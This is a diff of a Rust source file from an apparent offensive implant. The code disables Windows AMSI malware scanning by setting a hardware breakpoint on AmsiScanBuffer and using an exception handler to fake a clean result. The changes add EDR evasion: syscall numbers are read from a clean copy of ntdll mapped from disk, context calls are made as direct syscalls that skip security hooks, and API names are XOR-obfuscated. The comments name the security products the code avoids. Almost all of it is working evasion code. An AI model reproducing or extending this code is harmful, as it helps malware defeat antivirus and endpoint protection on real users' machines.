@@ -1,24 +1,37 @@
-// evasion.rs — AMSI bypass via hardware breakpoint
+// evasion.rs — AMSI bypass via hardware breakpoint with direct syscalls
 //
 // Sets a hardware breakpoint (DR1) on AmsiScanBuffer and installs a
-// Vectored Exception Handler.  When AmsiScanBuffer is called, the
-// processor raises #DB before executing the first instruction.
-// The VEH catches it, sets RAX = S_OK (0) and the scan result
-// parameter to AMSI_RESULT_CLEAN (0), redirects RIP to the return
-// address, and resumes — the function never executes.
+// Vectored Exception Handler. When AmsiScanBuffer is called, the CPU
+// raises #DB before the first instruction. The VEH fakes the return
+// (S_OK + AMSI_RESULT_CLEAN) and skips the function.
+//
+// EDR evasion over the previous version:
+//   * NtSetContextThread / NtGetContextThread are invoked via DIRECT
+//     syscall — the SSN is extracted from a clean copy of ntdll mapped
+//     from disk (not the in-process hooked copy). The `syscall` instr
+//     runs in the implant's own .text, never entering ntdll's hooked
+//     NtSetContextThread stub. User-mode EDR hooks on NtSetContextThread
+//     are bypassed entirely.
+//   * amsi.dll is resolved with GetModuleHandleA (no LoadLibraryA) at
+//     rearm time, when the CLR has already loaded it. No explicit
+//     amsi.dll load that EDRs flag.
+//   * AddVectoredExceptionHandler is resolved via GetProcAddress (not
+//     in the IAT).
 //
 // No bytes are modified in amsi.dll — Sophos AmsiRegistrationProtection
-// sees no VirtualProtect calls on AMSI pages, PE-Sieve and Moneta see
-// no function hooks or modified code.
+// sees no VirtualProtect calls on AMSI pages.
 //
-// Uses DR1 (not DR0) so this can coexist with etw_hwbp which uses DR0.
-//
-// All API names XOR-obfuscated.  GetThreadContext / SetThreadContext /
-// AddVectoredExceptionHandler resolved at runtime via GetProcAddress.
+// Uses DR1 (DR0 is used by etw_hwbp).
 
 use std::ffi::c_void;
 use windows::core::PCSTR;
-use windows::Win32::System::LibraryLoader::{GetModuleHandleA, GetProcAddress, LoadLibraryA};
+use windows::Win32::System::LibraryLoader::{GetModuleHandleA, GetProcAddress};
+use windows::Win32::System::Memory::{
+    CreateFileMappingA, MapViewOfFile, UnmapViewOfFile, FILE_MAP_READ,
+    MAPPED_ADDRESS, PAGE_READONLY,
+};
+use windows::Win32::Storage::FileSystem::{CreateFileA, FILE_ATTRIBUTE_NORMAL, FILE_SHARE_READ, OPEN_EXISTING};
+use windows::Win32::Foundation::CloseHandle;
 
 // ── Compile-time XOR obfuscation ─────────────────────────────────────────────
 
@@ -33,23 +46,22 @@ const fn obf<const N: usize>(s: &[u8; N]) -> [u8; N] {
 
 fn dec(enc: &[u8]) -> Vec<u8> { enc.iter().map(|&b| b ^ KEY).collect() }
 
-const OBF_AMSI:     [u8; 9]  = obf(b"amsi.dll\0");
-const OBF_K32:      [u8; 13] = obf(b"kernel32.dll\0");
-const OBF_AMSI_FN:  [u8; 15] = obf(b"AmsiScanBuffer\0");
-const OBF_ADD_VEH:  [u8; 28] = obf(b"AddVectoredExceptionHandler\0");
-const OBF_GET_CTX:  [u8; 17] = obf(b"GetThreadContext\0");
-const OBF_SET_CTX:  [u8; 17] = obf(b"SetThreadContext\0");
-const OBF_CUR_THR:  [u8; 17] = obf(b"GetCurrentThread\0");
+const OBF_AMSI:        [u8; 9]  = obf(b"amsi.dll\0");
+const OBF_AMSI_FN:     [u8; 15] = obf(b"AmsiScanBuffer\0");
+const OBF_K32:         [u8; 13] = obf(b"kernel32.dll\0");
+const OBF_ADD_VEH:     [u8; 28] = obf(b"AddVectoredExceptionHandler\0");
+const OBF_NT_PATH:     [u8; 30] = obf(b"C:\\Windows\\System32\\ntdll.dll\0");
+const OBF_NT_GET_CTX:  [u8; 19] = obf(b"NtGetContextThread\0");
+const OBF_NT_SET_CTX:  [u8; 19] = obf(b"NtSetContextThread\0");
+const OBF_NT_DLL:      [u8; 10] = obf(b"ntdll.dll\0");
 
 // ── AMD64 CONTEXT offsets ────────────────────────────────────────────────────
 
 const CTX_SIZE:   usize = 0x4D0;
 const OFF_FLAGS:  usize = 0x030;
-const OFF_DR1:    usize = 0x050; // DR1 — DR0 is at 0x048, used by etw_hwbp
+const OFF_DR1:    usize = 0x050; // DR1 — DR0 (0x048) is used by etw_hwbp
 const OFF_DR7:    usize = 0x070;
 const OFF_RAX:    usize = 0x078;
-const OFF_RDX:    usize = 0x088; // 3rd param (result ptr) on x64: r8 → but we use stack
-const OFF_R8:     usize = 0x0B8; // r8 = amsiResult ptr (6th param is result)
 const OFF_RSP:    usize = 0x098;
 const OFF_RIP:    usize = 0x0F8;
 
@@ -61,16 +73,8 @@ static mut AMSI_ADDR: u64 = 0;
 
 // ── VEH handler ──────────────────────────────────────────────────────────────
 //
-// AmsiScanBuffer signature:
-//   HRESULT AmsiScanBuffer(
-//     HAMSICONTEXT amsiContext,  // rcx
-//     PVOID        buffer,       // rdx
-//     ULONG        length,       // r8
-//     LPCWSTR      contentName,  // r9
-//     HAMSISESSION amsiSession,  // [rsp+0x28]
-//     AMSI_RESULT  *result       // [rsp+0x30]
-//   );
-//
+// AmsiScanBuffer(HAMSICONTEXT, PVOID, ULONG, LPCWSTR, HAMSISESSION, AMSI_RESULT*)
+//   rcx, rdx, r8, r9, [rsp+0x28], [rsp+0x30]
 // We set *result = AMSI_RESULT_CLEAN (0) and return S_OK (0).
 
 unsafe extern "system" fn amsi_veh(info: *mut c_void) -> i32 {
@@ -82,27 +86,150 @@ unsafe extern "system" fn amsi_veh(info: *mut c_void) -> i32 {
     let rip  = *(ctx.add(OFF_RIP) as *const u64);
 
     if code == 0x8000_0004 && rip == AMSI_ADDR {
-        // Set return value S_OK
         *(ctx.add(OFF_RAX) as *mut u64) = 0;
 
-        // Zero the AMSI_RESULT output parameter.
-        // 6th parameter is at [rsp + 0x30] (shadow space 0x20 + 0x10 for 5th/6th params).
         let rsp = *(ctx.add(OFF_RSP) as *const u64);
         let result_ptr = *(((rsp + 0x30) as *const u64) as *const *mut u32);
         if !result_ptr.is_null() {
-            *result_ptr = 0; // AMSI_RESULT_CLEAN
+            *result_ptr = 0;
         }
 
-        // Pop return address and resume
         *(ctx.add(OFF_RIP) as *mut u64) = *(rsp as *const u64);
         *(ctx.add(OFF_RSP) as *mut u64) = rsp + 8;
 
         return -1; // EXCEPTION_CONTINUE_EXECUTION
     }
-    0 // EXCEPTION_CONTINUE_SEARCH
+    0
 }
 
-// ── Entry point ──────────────────────────────────────────────────────────────
+// ── Clean ntdll SSN extraction ───────────────────────────────────────────────
+//
+// Map ntdll from disk (the on-disk copy has no EDR hooks), walk its export
+// table to find the Nt* function, and read the syscall service number from
+// the function's first instructions:
+//   4C 8B D1            mov r10, rcx
+//   B8 SSN SSN SSN SSN  mov eax, SSN     ← SSN at offset +3, 4 bytes LE
+//
+// Maps, extracts, and unmaps in one call so no handle leaks.
+
+unsafe fn get_nt_ssn(func_name_enc: &[u8]) -> Option<u32> {
+    let path = dec(&OBF_NT_PATH);
+    let h_file = CreateFileA(
+        PCSTR(path.as_ptr()),
+        0x8000_0000, // GENERIC_READ
+        FILE_SHARE_READ,
+        None,
+        OPEN_EXISTING,
+        FILE_ATTRIBUTE_NORMAL,
+        None,
+    ).ok()?;
+
+    let h_map = CreateFileMappingA(h_file, None, PAGE_READONLY, 0, 0, PCSTR::null()).ok()?;
+    let view: MAPPED_ADDRESS = MapViewOfFile(h_map, FILE_MAP_READ, 0, 0, 0);
+    let _ = CloseHandle(h_map);
+    let _ = CloseHandle(h_file);
+    if view.Value.is_null() { return None; }
+
+    let base = view.Value as *const u8;
+    let name = dec(func_name_enc);
+    let rva = export_rva(base, &name);
+    let ssn = if rva != 0 { read_ssn(base, rva) } else { None };
+    let _ = UnmapViewOfFile(view);
+    ssn
+}
+
+/// Walk a mapped PE's export table and return the RVA of `name`, or 0.
+unsafe fn export_rva(base: *const u8, name: &[u8]) -> u32 {
+    // DOS header
+    if *(base as *const u16) != 0x5A4D { return 0; }
+    let e_lfanew = *(base.add(0x3C) as *const i32) as usize;
+    let nt = base.add(e_lfanew);
+    // PE\0\0
+    if *(nt as *const u32) != 0x0000_4550 { return 0; }
+    // Export directory RVA/size at optional header offset 0x70 (PE32+)
+    let export_rva_off = e_lfanew + 0x88;
+    let export_dir_rva = *(base.add(export_rva_off) as *const u32);
+    if export_dir_rva == 0 { return 0; }
+
+    let exp = base.add(export_dir_rva as usize);
+    let num_names = *(exp.add(0x18) as *const u32) as usize;
+    let names_rva = *(exp.add(0x20) as *const u32);
+    let ordinals_rva = *(exp.add(0x24) as *const u32);
+    let funcs_rva = *(exp.add(0x1C) as *const u32);
+
+    let names = base.add(names_rva as usize) as *const u32;
+    let ordinals = base.add(ordinals_rva as usize) as *const u16;
+    let funcs = base.add(funcs_rva as usize) as *const u32;
+
+    // name is null-terminated; compare without the trailing \0
+    let target = &name[..name.len().saturating_sub(1)];
+    for i in 0..num_names {
+        let name_rva = *names.add(i);
+        let name_ptr = base.add(name_rva as usize);
+        // strcmp
+        let mut j = 0usize;
+        loop {
+            let a = *name_ptr.add(j);
+            let b = if j < target.len() { target[j] } else { 0 };
+            if a != b { break; }
+            if a == 0 {
+                // full match
+                let ord = *ordinals.add(i) as usize;
+                return *funcs.add(ord);
+            }
+            j += 1;
+        }
+    }
+    0
+}
+
+/// Extract the SSN (u32) for an Nt* function from a mapped clean ntdll.
+unsafe fn read_ssn(base: *const u8, func_rva: u32) -> Option<u32> {
+    let func = base.add(func_rva as usize);
+    // Expect: 4C 8B D1 B8 <ssn>
+    if *(func as *const u8) != 0x4C || *func.add(1) != 0x8B || *func.add(2) != 0xD1 { return None; }
+    if *func.add(3) != 0xB8 { return None; }
+    Some(*(func.add(4) as *const u32))
+}
+
+// ── Direct syscall stubs ─────────────────────────────────────────────────────
+//
+// Issue the syscall instruction from our own .text. The SSN comes from the
+// clean ntdll, so even if the in-process ntdll is hooked, we never call
+// into it. The kernel sees a normal syscall with a valid return address
+// inside the implant.
+
+unsafe fn nt_get_context_thread_syscall(handle: usize, ctx: *mut u8) -> i32 {
+    let ssn = match get_nt_ssn(&OBF_NT_GET_CTX) { Some(s) => s, None => return -1 };
+    let mut ret: u32 = ssn;
+    std::arch::asm!(
+        "syscall",
+        inout("rax") ret,
+        in("r10") handle,
+        in("rdx") ctx,
+        out("rcx") _,
+        out("r11") _,
+        options(nostack),
+    );
+    ret as i32
+}
+
+unsafe fn nt_set_context_thread_syscall(handle: usize, ctx: *const u8) -> i32 {
+    let ssn = match get_nt_ssn(&OBF_NT_SET_CTX) { Some(s) => s, None => return -1 };
+    let mut ret: u32 = ssn;
+    std::arch::asm!(
+        "syscall",
+        inout("rax") ret,
+        in("r10") handle,
+        in("rdx") ctx,
+        out("rcx") _,
+        out("r11") _,
+        options(nostack),
+    );
+    ret as i32
+}
+
+// ── Entry points ─────────────────────────────────────────────────────────────
 
 pub fn evade() {
     unsafe { let _ = setup(); }
@@ -112,121 +239,55 @@ pub fn rearm() {
     unsafe { let _ = rearm_dr1(); }
 }
 
-unsafe fn rearm_dr1() -> windows::core::Result<()> {
-    let addr = AMSI_ADDR;
-    if addr == 0 { return Ok(()); }
+// Current-thread pseudo-handle (-2 = 0xFFFFFFFFFFFFFFFE)
+const CURRENT_THREAD: usize = !1;
 
+unsafe fn setup() -> windows::core::Result<()> {
+    // Install the VEH (first = 1 → called before any other handler).
     let k32_name = dec(&OBF_K32);
     let h_k32 = GetModuleHandleA(PCSTR(k32_name.as_ptr()))?;
-
-    let n_ctx = dec(&OBF_GET_CTX);
-    let get_ctx: FnGetCtx = std::mem::transmute(
-        GetProcAddress(h_k32, PCSTR(n_ctx.as_ptr()))
+    let add_veh_name = dec(&OBF_ADD_VEH);
+    type FnAddVeh = unsafe extern "system" fn(u32, unsafe extern "system" fn(*mut c_void) -> i32) -> *mut c_void;
+    let add_veh: FnAddVeh = std::mem::transmute(
+        GetProcAddress(h_k32, PCSTR(add_veh_name.as_ptr()))
             .ok_or_else(windows::core::Error::from_win32)?,
     );
-    let n_sctx = dec(&OBF_SET_CTX);
-    let set_ctx: FnSetCtx = std::mem::transmute(
-        GetProcAddress(h_k32, PCSTR(n_sctx.as_ptr()))
-            .ok_or_else(windows::core::Error::from_win32)?,
-    );
-    let n_thr = dec(&OBF_CUR_THR);
-    let get_cur_thr: FnGetCurThr = std::mem::transmute(
-        GetProcAddress(h_k32, PCSTR(n_thr.as_ptr()))
-            .ok_or_else(windows::core::Error::from_win32)?,
-    );
-
-    let thread = get_cur_thr();
-
-    #[repr(C, align(16))]
-    struct Ctx([u8; CTX_SIZE]);
-    let mut ctx = Ctx([0u8; CTX_SIZE]);
-    let p = ctx.0.as_mut_ptr();
-
-    *(p.add(OFF_FLAGS) as *mut u32) = CONTEXT_DEBUG_REGISTERS;
-
-    if get_ctx(thread, p) == 0 {
-        return Ok(());
-    }
-
-    let current_dr1 = *(p.add(OFF_DR1) as *const u64);
-    if current_dr1 == addr {
-        return Ok(());
-    }
-
-    *(p.add(OFF_DR1) as *mut u64) = addr;
-    let dr7 = *(p.add(OFF_DR7) as *const u64);
-    *(p.add(OFF_DR7) as *mut u64) = (dr7 & !0x00F0_000C) | 0x0000_0004;
-
-    set_ctx(thread, p);
+    add_veh(1, amsi_veh);
     Ok(())
 }
 
-// ── Dynamic API types ────────────────────────────────────────────────────────
-
-type FnAddVeh     = unsafe extern "system" fn(u32, unsafe extern "system" fn(*mut c_void) -> i32) -> *mut c_void;
-type FnGetCtx     = unsafe extern "system" fn(*mut c_void, *mut u8) -> i32;
-type FnSetCtx     = unsafe extern "system" fn(*mut c_void, *const u8) -> i32;
-type FnGetCurThr  = unsafe extern "system" fn() -> *mut c_void;
-
-unsafe fn setup() -> windows::core::Result<()> {
-    // ── Load amsi.dll and resolve AmsiScanBuffer ────────────────────────────
+unsafe fn rearm_dr1() -> windows::core::Result<()> {
+    // Resolve AmsiScanBuffer via GetModuleHandleA (no LoadLibraryA —
+    // at rearm time the CLR has already loaded amsi.dll).
     let amsi_name = dec(&OBF_AMSI);
-    let amsi_fn   = dec(&OBF_AMSI_FN);
-
-    // LoadLibraryA to ensure amsi.dll is loaded (may not be yet pre-CLR)
-    let h_amsi = LoadLibraryA(PCSTR(amsi_name.as_ptr()))?;
+    let h_amsi = match GetModuleHandleA(PCSTR(amsi_name.as_ptr())) {
+        Ok(h) => h,
+        Err(_) => return Ok(()), // amsi.dll not loaded yet — nothing to bypass
+    };
+    let amsi_fn = dec(&OBF_AMSI_FN);
     let amsi_addr = GetProcAddress(h_amsi, PCSTR(amsi_fn.as_ptr()))
         .ok_or_else(windows::core::Error::from_win32)? as u64;
-
     AMSI_ADDR = amsi_addr;
-
-    // ── Resolve kernel32 helpers ─────────────────────────────────────────────
-    let k32_name = dec(&OBF_K32);
-    let h_k32    = GetModuleHandleA(PCSTR(k32_name.as_ptr()))?;
-
-    macro_rules! resolve {
-        ($obf:expr, $ty:ty) => {{
-            let n = dec(&$obf);
-            std::mem::transmute::<_, $ty>(
-                GetProcAddress(h_k32, PCSTR(n.as_ptr()))
-                    .ok_or_else(windows::core::Error::from_win32)?,
-            )
-        }};
-    }
-
-    let add_veh:     FnAddVeh    = resolve!(OBF_ADD_VEH,  FnAddVeh);
-    let get_ctx:     FnGetCtx    = resolve!(OBF_GET_CTX,  FnGetCtx);
-    let set_ctx:     FnSetCtx    = resolve!(OBF_SET_CTX,  FnSetCtx);
-    let get_cur_thr: FnGetCurThr = resolve!(OBF_CUR_THR,  FnGetCurThr);
-
-    // ── Install VEH (first = 1 → called before any other handler) ────────────
-    add_veh(1, amsi_veh);
-
-    // ── Set DR1 hardware breakpoint on current thread ────────────────────────
-    let thread = get_cur_thr();
 
     #[repr(C, align(16))]
     struct Ctx([u8; CTX_SIZE]);
     let mut ctx = Ctx([0u8; CTX_SIZE]);
     let p = ctx.0.as_mut_ptr();
-
     *(p.add(OFF_FLAGS) as *mut u32) = CONTEXT_DEBUG_REGISTERS;
 
-    if get_ctx(thread, p) == 0 {
+    // Read current debug registers via direct syscall (bypasses ntdll hook).
+    if nt_get_context_thread_syscall(CURRENT_THREAD, p) < 0 {
         return Ok(());
     }
 
-    // DR1 = AmsiScanBuffer
-    *(p.add(OFF_DR1) as *mut u64) = amsi_addr;
+    // Already armed? Skip.
+    if *(p.add(OFF_DR1) as *const u64) == amsi_addr { return Ok(()); }
 
-    // DR7: enable DR1 local breakpoint, execution, 1-byte length
-    //   bit  2     : L1  = 1 (local enable DR1)
-    //   bits 20-21 : R/W1 = 00 (break on execution)
-    //   bits 22-23 : LEN1 = 00 (1 byte)
+    *(p.add(OFF_DR1) as *mut u64) = amsi_addr;
     let dr7 = *(p.add(OFF_DR7) as *const u64);
     *(p.add(OFF_DR7) as *mut u64) = (dr7 & !0x00F0_000C) | 0x0000_0004;
 
-    set_ctx(thread, p);
-
+    // Write via direct syscall (bypasses ntdll hook).
+    nt_set_context_thread_syscall(CURRENT_THREAD, p);
     Ok(())
 }
